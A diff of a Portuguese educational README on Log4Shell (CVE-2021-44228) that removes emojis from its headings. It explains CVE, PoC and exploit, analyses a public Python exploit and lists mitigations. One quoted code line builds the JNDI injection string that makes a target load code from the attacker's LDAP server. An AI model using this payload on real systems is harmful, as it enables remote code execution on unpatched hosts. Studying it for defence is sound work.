@@ -1,11 +1,11 @@
 # Análise Técnica de Vulnerabilidades: Do Registro CVE ao Exploit Prático (Estudo de Caso Log4Shell)
 
-## 📌 Introdução
+## Introdução
 Este repositório documenta um estudo analítico sobre o ciclo de vida de uma vulnerabilidade cibernética. O objetivo é demonstrar na prática como uma falha teórica registrada como **CVE** se transforma em uma Prova de Conceito (**PoC**) funcional, utilizando como base de estudo a histórica vulnerabilidade **Log4Shell (CVE-2021-44228)**.
 
 ---
 
-## 🛠️ Fundamentos: CVE vs. PoC vs. Exploit
+## Fundamentos: CVE vs. PoC vs. Exploit
 
 Para entender a dinâmica da segurança ofensiva e defensiva, é preciso diferenciar três pilares:
 
@@ -19,7 +19,7 @@ O [Exploit-DB](https://exploit-db.com) funciona como um arquivo público dessas 
 
 ---
 
-## 🔬 Estudo de Caso: Log4Shell (CVE-2021-44228)
+## Estudo de Caso: Log4Shell (CVE-2021-44228)
 
 ### O que é o Log4j?
 O **Log4j** é uma biblioteca de código aberto desenvolvida em **Java** pela Apache, utilizada por milhões de aplicações globais com o único propósito de registrar históricos de eventos (logs) do sistema.
@@ -35,7 +35,7 @@ O fluxo do ataque ocorre em 4 passos:
 
 ---
 
-## 💻 Análise do Código (Exploit de kozmer)
+## Análise do Código (Exploit de kozmer)
 
 O script analisado (`Apache Log4j 2 - Remote Code Execution (RCE)`) utiliza **Python** como a linguagem de automação (o maestro) para atacar e comprometer um alvo estruturado em **Java**.
 
@@ -69,7 +69,7 @@ sendme = ("\${jndi:ldap://%s:1389/a}") % (userip)
 
 ---
 
-## 🎯 O Impacto no Mundo Real e a Cadeia do Crime
+## O Impacto no Mundo Real e a Cadeia do Crime
 
 A exploração bem-sucedida do Log4Shell não visa apenas "quebrar" sistemas, mas sim alimentar um ecossistema cibercriminoso altamente lucrativo através de:
 
@@ -80,7 +80,7 @@ A exploração bem-sucedida do Log4Shell não visa apenas "quebrar" sistemas, ma
 
 ---
 
-## 🛡️ Mitigação e Defesa
+## Mitigação e Defesa
 Para mitigar a CVE-2021-44228, a comunidade de segurança adotou as seguintes medidas:
 * **Atualização:** Upgrade imediato do Log4j para versões superiores à `2.15.0` (onde o JNDI foi desabilitado por padrão).
 * **Parâmetro de JVM:** Aplicação da flag `formatMsgNoLookups=true` em sistemas antigos para impedir que o Log4j interprete as strings de conexões externas.
